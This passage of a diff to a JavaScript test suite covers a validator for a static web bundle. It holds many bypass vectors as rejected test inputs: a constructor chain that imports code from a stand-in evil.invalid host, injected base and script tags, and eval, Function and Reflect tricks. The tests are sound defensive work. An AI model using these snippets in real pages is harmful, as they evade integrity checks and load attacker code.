-      html: '<script type="module">const x = `${import("./bad_sub.js")}`; import("./d2s_web.js");</script>',
-      expect: /dynamic import\(\) specifier is not the required static glue path/,
-      forbid: 'bad_sub.js',
-    },
-    {
-      name: 'template-await-import-substitution',
-      html: '<script type="module">const x = `${await import("./bad_await.js")}`; import("./d2s_web.js");</script>',
-      expect: /dynamic import\(\) specifier is not the required static glue path/,
-      forbid: 'bad_await.js',
-    },
-    {
-      name: 'long-binding-decoy-import',
-      html: `<script type="module">import { ${Array.from({ length: 260 }, (_, i) => `b${i}`).join(', ')} } from "./d2s_web.js"; import { x } from "./bad_long.js";</script>`,
-      expect: /module script import specifier is not the required static glue path/,
-      forbid: 'bad_long.js',
-    },
-    {
-      name: 'inline-syntax-error',
-      html: '<script type="module">const = ;</script>',
-      expect: /not valid ECMAScript module syntax/,
-    },
-    {
-      name: 'inline-absolute-synthetic-wasm-url',
-      html: '<script type="module">import("./d2s_web.js"); const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);</script>',
-      expect: /does not resolve to the required root module/,
-      forbid: 'https://d2s.invalid',
-    },
-    {
-      name: 'inline-constructor-bypass',
-      html: `<script type="module">import("./d2s_web.js"); const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")');</script>`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: 'constructor',
-    },
+test('HTML structural validation uses parse5; modified HTML fails exact pinned-source equality', async (t) => {
+  const parsers = await loadParsers();
+  const trackedHtml = readFileSync(join(REPO_ROOT, 'apps', 'd2s-web', 'web', 'index.html'));
+  const trackedText = trackedHtml.toString('utf8');
+  assert.deepEqual(validateHtmlEntry(trackedText, parsers).violations, []);
+
+  const structuralCases = [
+    ['classic-script', '<script>console.log(1)</script>'],
+    ['nomodule', '<script type="module" nomodule>import("./d2s_web.js")</script>'],
+    ['nbsp-type', '<script type="\u00a0module">import("./d2s_web.js")</script>'],
+    ['base', '<base href="https://evil.invalid/"><script type="module">import("./d2s_web.js")</script>'],
+    ['foreign-svg', '<svg></svg><script type="module">import("./d2s_web.js")</script>'],
+    ['importmap', '<script type="importmap">{}</script><script type="module">import("./d2s_web.js")</script>'],
+    ['duplicate-attrs', '<script type="module" type="module">import("./d2s_web.js")</script>'],
+    ['wrong-import', '<script type="module">import("./other.js")</script>'],
+    ['nonliteral-import', '<script type="module">import(name)</script>'],
+    ['inline-no-import', '<script type="module">console.log(1)</script>'],
+    ['template-decoy', '<template><script type="module">import("./d2s_web.js")</script></template>'],
+    ['style-decoy', '<style>/* <script type="module">import("./d2s_web.js")</script> */</style>'],
+    ['textarea-decoy', '<textarea><script type="module">import("./d2s_web.js")</script></textarea>'],
+    ['unclosed-script', '<script type="module">await import("./d2s_web.js");'],
   ];
-  for (const testCase of badCases) {
-    const pages = join(rootDir, testCase.name);
-    writeValidPages(pages, { 'index.html': Buffer.from(testCase.html) });
-    const result = runCli(['--root', pages]);
-    if (testCase.expect === null) {
-      assert.equal(result.status, 0, `${testCase.name}: ${result.stdout}\\n${result.stderr}`);
-      continue;
-    }
-    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_HTML_JS_REF\] "index\.html"/, testCase.name);
-    assert.match(result.stderr, testCase.expect, testCase.name);
-    if (testCase.forbid !== undefined) {
-      assert.ok(!result.stderr.includes(testCase.forbid), `${testCase.name}: offending literal must not be echoed`);
-    }
+  for (const [name, html] of structuralCases) {
+    const result = validateHtmlEntry(html, parsers);
+    assert.ok(result.violations.length > 0, `${name}: expected structural violations`);
+    assert.ok(
+      result.violations.every((violation) => violation.code === 'ERR_HTML_JS_REF'),
+      `${name}: ${JSON.stringify(result.violations)}`,
+    );
   }
 
-  // Positive: a real module import alongside template substitutions that have
-  // no dependency/URL/dynamic-code content is accepted.
-  const okPages = join(rootDir, 'good-template');
-  writeValidPages(okPages, {
-    'index.html': Buffer.from('<script type="module">const a = `value=${1 + 2}`; import("./d2s_web.js");</script>'),
+  const rootDir = tempDir(t, 'html-pinned-source');
+  // A syntactically valid but changed bootstrap (extra comment) is rejected by
+  // exact pinned-source equality without any JavaScript semantic classifier.
+  const plausible = join(rootDir, 'plausible');
+  writeValidPages(plausible, { 'index.html': Buffer.from(`${trackedText}\n<!-- extra -->\n`) });
+  let cli = runCli(['--root', plausible]);
+  assert.equal(cli.status, 1, `${cli.stdout}\n${cli.stderr}`);
+  assert.match(cli.stderr, /\[ERR_HTML_NOT_PINNED_SOURCE\] "index\.html"/);
+
+  // A structurally invalid bootstrap gets both the parse5 structural violation
+  // and the exact source mismatch.
+  const structural = join(rootDir, 'structural');
+  writeValidPages(structural, {
+    'index.html': Buffer.from(trackedText.replace('</body>', '<script src="./evil.js"></script></body>')),
   });
-  const okResult = runCli(['--root', okPages]);
-  assert.equal(okResult.status, 0, `${okResult.stdout}\\n${okResult.stderr}`);
-});
-
-test('ECMAScript AST rejects template substitutions, computed URL, aliases, division and split wasm fragments', (t) => {
-  const rootDir = tempDir(t, 'js-parser-cases');
-  const cases = [
-    {
-      name: 'template-new-url-substitution',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const x = `${new URL("decoy_bg.wasm", import.meta.url)}`;',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'template-nonliteral-new-url',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const x = `${new URL(evilVar, import.meta.url)}`;',
-      expect: /not a static string literal/,
-    },
-    {
-      name: 'division-regex-url',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); x++ / new URL("decoy_bg.wasm", import.meta.url)/y;',
-      expect: /does not resolve to the required root module/,
-      forbid: 'decoy_bg.wasm',
-    },
-    {
-      name: 'computed-global-url-alias',
-      js: 'const U = globalThis["URL"]; const u = new U("d2s_web_bg.wasm", import.meta.url);',
-      expect: /computed member access on a global object|URL-named member/,
-    },
-    {
-      name: 'computed-new-global-url',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const u = new globalThis["URL"]("d2s_web_bg.wasm", import.meta.url);',
-      expect: /URL-named member callee|computed member access/,
-    },
-    {
-      name: 'split-literal-variable',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const x = "evil.wa" + variable;',
-      expect: /dynamic string concatenation/,
-      forbid: 'evil.wa',
-    },
-    {
-      name: 'template-static-substitution-wasm',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const x = `evil.wa${"sm"}`;',
-      expect: /wasm specifier does not resolve|dynamic template literal/,
-      forbid: 'evil.wa',
-    },
-    {
-      name: 'syntax-error',
-      js: 'const = ;',
-      expect: /ERR_JS_SYNTAX|not valid ECMAScript module syntax/,
-    },
-    {
-      name: 'glue-static-import-decoy',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); import "./bad_glue.js";',
-      expect: /module import|not the required static glue path|pinned static bundle shape/,
-      forbid: 'bad_glue.js',
-    },
-  ];
-  for (const testCase of cases) {
-    const pages = join(rootDir, testCase.name);
-    writeValidPages(pages, { 'd2s_web.js': Buffer.from(testCase.js) });
-    const result = runCli(['--root', pages]);
-    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE|SYNTAX)\] "d2s_web\.js"/, testCase.name);
-    assert.match(result.stderr, testCase.expect, testCase.name);
-    if (testCase.forbid !== undefined) {
-      assert.ok(!result.stderr.includes(testCase.forbid), `${testCase.name}: offending literal must not be echoed`);
-    }
-  }
+  cli = runCli(['--root', structural]);
+  assert.equal(cli.status, 1, `${cli.stdout}\n${cli.stderr}`);
+  assert.match(cli.stderr, /\[ERR_HTML_JS_REF\] "index\.html"/);
+  assert.match(cli.stderr, /\[ERR_HTML_NOT_PINNED_SOURCE\]/);
 });
 
 test('diagnostics and JSON report do not echo offending private paths or specifiers', (t) => {
@@ -1592,7 +1420,7 @@ test('diagnostics and JSON report do not echo offending private paths or specifi
   }
   const report = JSON.parse(reportText);
   assert.equal(report.withinLimit, false);
-  assert.ok(report.violations.some((v) => v.code === 'ERR_JS_WASM_REF'));
+  assert.ok(report.violations.some((v) => v.code === 'ERR_JS_NOT_PINNED_OUTPUT'));
 });
 
 test('ancestor directory replacement during scan is detected by ancestor identity chain', (t) => {
@@ -1604,7 +1432,7 @@ test('ancestor directory replacement during scan is detected by ancestor identit
   writeValidPages(pages);
   const rootInfo = validateRoot(pages, base);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onBeforeReadDirectory: ({ relativePath }) => {
         if (relativePath === '.' && !swapped) {
@@ -1631,7 +1459,7 @@ test('final root revalidation hook swap is detected after final check', (t) => {
   writeValidPages(outside, { 'outside-only.txt': Buffer.from('outside') });
   const rootInfo = validateRoot(pages, base);
   let swapped = false;
-  const result = checkStaticDirectory(rootInfo, {
+  const result = checkStaticDirectoryPinned(rootInfo, {
     hooks: {
       onAfterRootFinalRevalidation: () => {
         if (!swapped) {
@@ -1705,803 +1533,76 @@ test('broker rejects FIFO file swap without blocking and handles malformed JSON 
 });
 
 
-test('absolute/synthetic-origin wasm URLs and computed constructor bypass are rejected by CLI', (t) => {
-  const rootDir = tempDir(t, 'kimi-8650bce-cases');
-  const localForms = {
-    bare: 'const u = new URL("d2s_web_bg.wasm", import.meta.url);\n',
-    dotSlash: 'const u = new URL("./d2s_web_bg.wasm", import.meta.url);\n',
-    rootSlash: 'const u = new URL("/d2s_web_bg.wasm", import.meta.url);\n',
-  };
-  for (const [name, js] of Object.entries(localForms)) {
-    const pages = join(rootDir, `local-${name}`);
-    writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
-    const result = runCli(['--root', pages]);
-    assert.equal(result.status, 0, `${name}: ${result.stdout}\n${result.stderr}`);
-  }
-  const jsRejects = {
-    'absolute-synthetic': 'const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
-    'network-path': 'const u = new URL("//d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n',
-    'absolute-world': 'const u = new URL("https://world.example/d2s_web_bg.wasm", import.meta.url);\n',
-    'absolute-sibling-path': 'const u = new URL("https://d2s.invalid/other/d2s_web_bg.wasm", import.meta.url);\n',
-    'computed-constructor-chain': `const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")'); run();\n`,
-    'dot-constructor': 'const run = ({}).constructor;\n',
-    'template-constructor': 'const run = ({})[`constructor`];\n',
-    'concat-constructor': 'const run = ({})["con" + "structor"];\n',
-    'const-constructor-binding': 'const c = "constructor"; const run = ({})[c];\n',
-  };
-  for (const [name, js] of Object.entries(jsRejects)) {
-    const pages = join(rootDir, name);
+test('legacy JavaScript/HTML bypass vectors are rejected as non-pinned glue or modified HTML', (t) => {
+  const rootDir = tempDir(t, 'legacy-vectors');
+  const goodUrl = 'const good = new URL("d2s_web_bg.wasm", import.meta.url);\n';
+  const glueVectors = [
+    ['template-dynamic', `const bad = new URL(\`d2s_web_bg.wasm\${suffix}\`, import.meta.url);\n${goodUrl}`],
+    ['absolute-synthetic-url', `const u = new URL("https://d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n${goodUrl}`],
+    ['protocol-relative-url', `const u = new URL("//d2s.invalid/d2s_web_bg.wasm", import.meta.url);\n${goodUrl}`],
+    ['subdir-wasm-url', `const u = new URL("sub/d2s_web_bg.wasm", import.meta.url);\n${goodUrl}`],
+    ['dynamic-import-substitution', `const x = \`\${import("./bad_sub.js")}\`;\n${goodUrl}`],
+    ['template-await-import', `const x = \`\${await import("./bad_await.js")}\`;\n${goodUrl}`],
+    ['computed-constructor-chain', `const run = ({})["constructor"]["constructor"]('return import("https://evil.invalid/x.js")'); run();\n${goodUrl}`],
+    ['dot-constructor', `const run = ({}).constructor;\n${goodUrl}`],
+    ['reflect-get-sequence', `const F = Reflect.get(Object,(0,"constructor")); F("return 1")();\n${goodUrl}`],
+    ['reflect-get-array-keys', `const keys=["constructor"]; const F = Reflect.get(Object, keys[0]);\n${goodUrl}`],
+    ['reflect-set-constructor', `const o={}; Reflect.set(o,"constructor",()=>42);\n${goodUrl}`],
+    ['reflect-set-sequence', `const o={}; Reflect.set(o,(0,"constructor"),()=>42);\n${goodUrl}`],
+    ['reflect-construct-unknown', `function get(){return Reflect;} const R=get(); R.construct(class {},[]);\n${goodUrl}`],
+    ['reflect-assignment-alias', `let R; R=Reflect; R.construct(class {},[]);\n${goodUrl}`],
+    ['reflect-cleared-then-reassigned', `let R={}; R=Reflect; R.construct(class {},[]);\n${goodUrl}`],
+    ['nested-function-mutation', `let R={};function get(){R=Reflect;} get();R.construct(class {},[]);\n${goodUrl}`],
+    ['conditional-reflect', `const R=globalThis.flag ? {} : Reflect; R.construct(class {},[]);\n${goodUrl}`],
+    ['transitive-global-url', `const g=globalThis; const h=g; const U=h["URL"];\n${goodUrl}`],
+    ['computed-global-url', `const U=globalThis["URL"];\n${goodUrl}`],
+    ['object-alias-descriptor', `const O=Object; const F=O.getOwnPropertyDescriptor(O.getPrototypeOf(function(){}),"constructor").value; F("return 42")();\n${goodUrl}`],
+    ['globalthis-object-descriptor', `const F=globalThis.Object.getOwnPropertyDescriptor(globalThis.Object.getPrototypeOf(function(){}),"constructor").value;\n${goodUrl}`],
+    ['bare-descriptor-helper', `const F=getOwnPropertyDescriptor(Object.getPrototypeOf(function(){}),"constructor").value;\n${goodUrl}`],
+    ['descriptor-destructuring', `const {getOwnPropertyDescriptor: d}=Object; d(function(){},"constructor");\n${goodUrl}`],
+    ['object-get-own-property-names', `const names=Object.getOwnPropertyNames(Object.prototype);\n${goodUrl}`],
+    ['arbitrary-written-object', `const a={written:"evil."}, b={written:"wasm"}; fetch(a.written+b.written);\n${goodUrl}`],
+    ['arbitrary-length-property', `const s=({length:"evil."}); fetch(s.length+"wasm");\n${goodUrl}`],
+    ['custom-indexof-return', `const o={indexOf:()=>"evil."}; fetch(o.indexOf("x")+"wasm");\n${goodUrl}`],
+    ['custom-charCodeAt-return', `const o={charCodeAt:()=>"evil."}; fetch(o.charCodeAt(0)+"wasm");\n${goodUrl}`],
+    ['fake-passStringToWasm0', `function passStringToWasm0(arg){ const buf={length:"evil."}; return buf.length; }\n${goodUrl}`],
+    ['mutated-concat-two-unknowns', `let a="evil.wa";a+="";let b="sm";b+=""; const s=a+b;\n${goodUrl}`],
+    ['helper-concat', `function j(x,y){return x+y} const s=j("evil.wa","sm");\n${goodUrl}`],
+    ['template-arbitrary-written', `const a={written:"evil."},b={written:"wasm"}; fetch(\`\${a.written}\${b.written}\`);\n${goodUrl}`],
+    ['dynamic-eval-identifier', `eval("1");\n${goodUrl}`],
+    ['function-constructor', `const f = Function("return 1");\n${goodUrl}`],
+    ['for-of-reflect-property', `for (const k of ["constructor"]) { Reflect.get(Object, k); }\n${goodUrl}`],
+    ['destructuring-alias-write', `let R; ({R} = {R: Reflect}); R.construct(class {},[]);\n${goodUrl}`],
+    ['block-scope-mutation', `let R=Reflect; { R = {}; } R.construct(class {},[]);\n${goodUrl}`],
+    ['prototype-mutation', `const o={}; Object.defineProperty(o, "__proto__", {value: Reflect}); o.constructor;\n${goodUrl}`],
+    ['encoder-mutation', `cachedTextEncoder.encode = (x) => x; const e = cachedTextEncoder;\n${goodUrl}`],
+    ['wrapper-extraction', `const o={__wbg_get_0123456789abcdef:function(){}}; const f=o.__wbg_get_0123456789abcdef;\n${goodUrl}`],
+  ];
+  for (const [name, js] of glueVectors) {
+    const pages = join(rootDir, `js-${name}`);
     writeValidPages(pages, { 'd2s_web.js': Buffer.from(js) });
     const result = runCli(['--root', pages]);
     assert.equal(result.status, 1, `${name}: ${result.stdout}\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE)\]/);
-    assert.ok(!result.stderr.includes('https://'), 'absolute URLs must not be echoed');
-    assert.ok(!result.stderr.includes('constructor'), 'dangerous property names must not be echoed');
+    assert.match(result.stderr, /\[ERR_JS_NOT_PINNED_OUTPUT\] "d2s_web\.js"/, name);
+    assert.ok(!result.stderr.includes('evil'), `${name}: must not echo private/offending literals`);
+    assert.ok(!result.stderr.includes('constructor'), `${name}: must not echo glue contents`);
   }
-});
 
-
-test('DeepSeek transitive alias, computed property, Reflect and split-string vectors are rejected', (t) => {
-  const rootDir = tempDir(t, 'deepseek-alias-vectors');
-  const rejectCases = [
-    {
-      name: 'two-level-global-alias-construct',
-      js: [
-        'const g = globalThis;',
-        'const h = g;',
-        'const x = "R";',
-        'const U = h["U" + x + "L"];',
-        'const y = ".wa";',
-        'const s = "evil" + y + "sm";',
-        'const t = `evil${y}sm`;',
-        'const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-        'Reflect.construct(U, ["e" + "vil" + y + "sm", import.meta.url]);',
-        'fetch(U);',
-      ].join('\n'),
-      expect: /Reflect method|computed member access on a global|computed member property|wasm specifier|static string resolving to the URL/,
-      forbid: ['https://', 'evil.wa', 'private-pack', 'd2s.invalid'],
-    },
-    {
-      name: 'three-level-global-alias-dot',
-      js: 'const a = globalThis; const b = a; const c = b; const good = new URL("d2s_web_bg.wasm", import.meta.url); const U = c.URL;',
-      expect: /URL-named member|computed member|static string/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'two-level-global-alias-dynamic-key',
-      js: 'const a = globalThis; const b = a; const key = "URL"; const good = new URL("d2s_web_bg.wasm", import.meta.url); const U = b[key];',
-      expect: /computed member access on a global|computed member property|static string/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'two-level-global-alias-template-key',
-      js: 'const g = globalThis; const h = g; const x = "R"; const good = new URL("d2s_web_bg.wasm", import.meta.url); const U = h[`U${x}L`];',
-      expect: /computed member access on a global|computed member property|static string resolving to the URL|wasm specifier/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'split-wasm-alias-const',
-      js: 'const y0 = ".wa"; const y = y0; const s = "evil" + y + "sm"; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'split-wasm-alias-template',
-      js: 'const y0 = ".wa"; const y = y0; const t = `evil${y}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'dynamic-template-unknown-parts',
-      js: 'const y = getValue(); const t = `evil${y}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /dynamic template literal is not an allowlisted/,
-      forbid: ['evil', 'getValue'],
-    },
-    {
-      name: 'dynamic-concat-multiple-literals-unknown',
-      js: 'const y = getValue(); const s = "evil" + y + "sm"; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /multiple static literal pieces/,
-      forbid: ['evil', 'getValue'],
-    },
-    {
-      name: 'dynamic-concat-one-literal-unknown-format',
-      js: 'const y = getValue(); const s = "evil" + y; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /dynamic string concatenation is not an allowlisted/,
-      forbid: ['evil', 'getValue'],
-    },
-    {
-      name: 'dynamic-nested-template-unknown',
-      js: 'const y = getValue(); const t = `evil${`${y}`}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /dynamic template literal is not an allowlisted|multiple static literal/,
-      forbid: ['evil', 'getValue'],
-    },
-    {
-      name: 'reflect-get-global-dynamic-key',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const U = Reflect.get(globalThis, getKey());',
-      expect: /Reflect get\/has\/set is allowed only|Reflect property access on a global/,
-      forbid: ['getKey'],
-    },
-    {
-      name: 'split-wasm-concat-const',
-      js: 'const y = ".wa"; const s = "evil" + y + "sm"; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'split-wasm-template-const',
-      js: 'const y = ".wa"; const t = `evil${y}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'split-wasm-nested-template-const',
-      js: 'const y = ".wa"; const t = `evil${`${y}`}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'split-wasm-mutated-const',
-      js: 'let y = ".wa"; y = "x"; const s = "evil" + y + "sm"; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'split-wasm-mutated-template',
-      js: 'let y = "x"; y = ".wa"; const t = `evil${y}sm`; const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-      expect: /wasm specifier does not resolve/,
-      forbid: ['evil.wa'],
-    },
-    {
-      name: 'reflect-construct-recovered-url',
-      js: 'const g=globalThis; const h=g; const x="R"; const U=h["U"+x+"L"]; const good=new URL("d2s_web_bg.wasm", import.meta.url); Reflect.construct(U, ["e"+"vil"+"sm", import.meta.url]);',
-      expect: /Reflect|computed member|static string|wasm specifier/,
-      forbid: ['https://', 'evil'],
-    },
-    {
-      name: 'reflect-apply-recovered-url',
-      js: 'const g=globalThis; const h=g; const x="R"; const U=h["U"+x+"L"]; const good=new URL("d2s_web_bg.wasm", import.meta.url); Reflect.apply(U, null, ["e"+"vil"+"sm", import.meta.url]);',
-      expect: /Reflect|computed member|static string/,
-      forbid: ['https://', 'evil'],
-    },
-    {
-      name: 'reflect-construct-direct-url',
-      js: 'const good=new URL("d2s_web_bg.wasm", import.meta.url); Reflect.construct(URL, ["d2s_web_bg.wasm", import.meta.url]);',
-      expect: /Reflect method|URL identifier/,
-    },
-    {
-      name: 'reflect-alias',
-      js: 'const R = Reflect; const good=new URL("d2s_web_bg.wasm", import.meta.url); R.construct(URL, ["d2s_web_bg.wasm", import.meta.url]);',
-      expect: /Reflect method|Reflect access/,
-    },
-    {
-      name: 'reflect-construct-computed',
-      js: 'const good=new URL("d2s_web_bg.wasm", import.meta.url); const k="construct"; Reflect[k](URL, ["d2s_web_bg.wasm", import.meta.url]);',
-      expect: /Reflect method|Reflect access/,
-    },
-    {
-      name: 'reflect-get-global-url',
-      js: 'const good=new URL("d2s_web_bg.wasm", import.meta.url); const U = Reflect.get(globalThis, "URL");',
-      expect: /Reflect property access on a global|static string resolving to the URL|Reflect method/,
-    },
-    {
-      name: 'computed-eval-const',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const e = ({})["eval"];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['["eval"]', '"eval"'],
-    },
-    {
-      name: 'computed-function-const',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})["Function"];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['["Function"]', '"Function"'],
-    },
-    {
-      name: 'computed-concat-constructor',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})["con" + "structor"];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'computed-template-constructor',
-      js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})[`constructor`];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'free-property-alias-constructor',
-      js: 'const k = "constructor"; const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})[k];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'free-property-alias-function',
-      js: 'const k = "Function"; const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})[k];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['["Function"]', '"Function"'],
-    },
-    {
-      name: 'computed-mutated-constructor',
-      js: 'let k = "x"; k = "constructor"; const good = new URL("d2s_web_bg.wasm", import.meta.url); const f = ({})[k];',
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
+  // Old inline-module vectors are rejected as modified bootstrap HTML (and by
+  // structural/import rules where applicable). None are accepted merely
+  // because they resemble pinned glue syntax.
+  const trackedText = VALID_HTML.toString('utf8');
+  const inlineVectors = [
+    '<script type="module">import("./d2s_web.js"); const x = `${new URL("decoy_bg.wasm", import.meta.url)}`;</script>',
+    '<script type="module">import("./d2s_web.js"); const x = `value=${1 + 2}`;</script>',
+    '<script type="module">const F = Reflect.get(Object,(0,"constructor")); F("return 1")();</script>',
+    '<script type="module">let R; R=Reflect; R.construct(class {},[]);</script>',
   ];
-  for (const testCase of rejectCases) {
-    const pages = join(rootDir, testCase.name);
-    writeValidPages(pages, { 'd2s_web.js': Buffer.from(testCase.js) });
+  for (const [index, script] of inlineVectors.entries()) {
+    const pages = join(rootDir, `html-${index}`);
+    writeValidPages(pages, { 'index.html': Buffer.from(`${trackedText}\n${script}\n`) });
     const result = runCli(['--root', pages]);
-    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\n${result.stderr}`);
-    assert.match(result.stderr, /\[ERR_JS_(?:WASM_REF|MODULE_SHAPE|SYNTAX)\] "d2s_web\.js"/, testCase.name);
-    assert.match(result.stderr, testCase.expect, testCase.name);
-    for (const forbidden of testCase.forbid ?? []) {
-      assert.ok(!result.stderr.includes(forbidden), `${testCase.name}: must not echo ${forbidden}`);
-    }
+    assert.equal(result.status, 1, `inline-${index}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, /\[ERR_HTML_NOT_PINNED_SOURCE\] "index\.html"/, `inline-${index}`);
   }
-
-  // 100-level global alias and 100-level constant string chains must reject
-  // cleanly (no stack overflow/analyser bound crash).
-  const aliasChain = ['const a0 = globalThis;'];
-  for (let index = 1; index <= 100; index += 1) {
-    aliasChain.push(`const a${index} = a${index - 1};`);
-  }
-  aliasChain.push('const good = new URL("d2s_web_bg.wasm", import.meta.url);');
-  aliasChain.push('const U = a100["URL"];');
-  const aliasPages = join(rootDir, 'hundred-global-aliases');
-  writeValidPages(aliasPages, { 'd2s_web.js': Buffer.from(`${aliasChain.join('\n')}\n`) });
-  const aliasResult = runCli(['--root', aliasPages]);
-  assert.equal(aliasResult.status, 1, `${aliasResult.stdout}\n${aliasResult.stderr}`);
-  assert.match(aliasResult.stderr, /ERR_JS_MODULE_SHAPE/);
-  assert.ok(!aliasResult.stderr.includes('RangeError'));
-
-  const stringChain = ['const c0 = "R";'];
-  for (let index = 1; index <= 100; index += 1) {
-    stringChain.push(`const c${index} = c${index - 1};`);
-  }
-  stringChain.push('const U = "U" + c100 + "L";');
-  stringChain.push('const good = new URL("d2s_web_bg.wasm", import.meta.url);');
-  const stringPages = join(rootDir, 'hundred-string-chain');
-  writeValidPages(stringPages, { 'd2s_web.js': Buffer.from(`${stringChain.join('\n')}\n`) });
-  const stringResult = runCli(['--root', stringPages]);
-  assert.equal(stringResult.status, 1, `${stringResult.stdout}\n${stringResult.stderr}`);
-  assert.match(stringResult.stderr, /ERR_JS_MODULE_SHAPE/);
-  assert.ok(!stringResult.stderr.includes('RangeError'));
-
-  // Real Reflect.get/has/set calls matching pinned glue still pass.
-  const allowedReflectPages = join(rootDir, 'reflect-get-has-set-allowed');
-  writeValidPages(allowedReflectPages, {
-    'd2s_web.js': Buffer.from(
-      [
-        'function __wbg_get(arg0, arg1) { return Reflect.get(arg0, arg1); }',
-        'function __wbg_has(arg0, arg1) { return Reflect.has(arg0, arg1); }',
-        'function __wbg_set(arg0, arg1, arg2) { return Reflect.set(arg0, arg1, arg2); }',
-        'const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-        'export { good };',
-      ].join('\n') + '\n',
-    ),
-  });
-  const allowedReflectResult = runCli(['--root', allowedReflectPages]);
-  assert.equal(allowedReflectResult.status, 0, `${allowedReflectResult.stdout}\n${allowedReflectResult.stderr}`);
-});
-
-test('inline HTML module scripts reject transitive aliases, computed eval/Function and Reflect construct', (t) => {
-  const rootDir = tempDir(t, 'inline-deepseek');
-  const base = 'import("./d2s_web.js"); ';
-  const cases = [
-    {
-      name: 'inline-computed-eval',
-      js: `const e = ({})["eval"];`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['["eval"]', '"eval"'],
-    },
-    {
-      name: 'inline-computed-function',
-      js: `const f = ({})["Function"];`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['["Function"]', '"Function"'],
-    },
-    {
-      name: 'inline-concat-constructor',
-      js: `const f = ({})["con" + "structor"];`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'inline-template-constructor',
-      js: `const f = ({})[\`constructor\`];`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'inline-free-property-alias',
-      js: `const k = "constructor"; const f = ({})[k];`,
-      expect: /dynamic-evaluation or reflection-named member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'inline-global-alias-2',
-      js: `const g = globalThis; const h = g; const x = "R"; const U = h["U" + x + "L"];`,
-      expect: /computed member access on a global|static string resolving to the URL|computed member property/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'inline-global-alias-template-key',
-      js: `const g = globalThis; const h = g; const x = "R"; const U = h[\`U\${x}L\`];`,
-      expect: /computed member access on a global|computed member property|static string resolving to the URL|wasm specifier/,
-      forbid: ['constructor'],
-    },
-    {
-      name: 'inline-split-wasm-alias',
